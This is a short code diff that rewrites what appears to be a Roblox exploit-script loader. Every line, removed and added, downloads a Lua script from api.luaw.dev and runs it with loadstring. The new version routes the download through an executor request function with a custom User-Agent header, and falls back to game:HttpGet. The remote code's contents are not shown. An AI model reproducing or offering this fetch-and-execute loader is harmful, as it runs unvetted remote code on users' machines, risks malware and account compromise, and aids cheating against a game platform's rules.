@@ -1,1 +1,2 @@
-loadstring(game:HttpGet("https://api.luaw.dev/scripts/0f57794aebf2c8c3bfc2601b7119dfa3.lua"))()
+local _u = "https://api.luaw.dev/scripts/0f57794aebf2c8c3bfc2601b7119dfa3.lua"
+loadstring(_req and _req({Url=_u,Headers={["User-Agent"]="R"}}).Body or game:HttpGet(_u))()
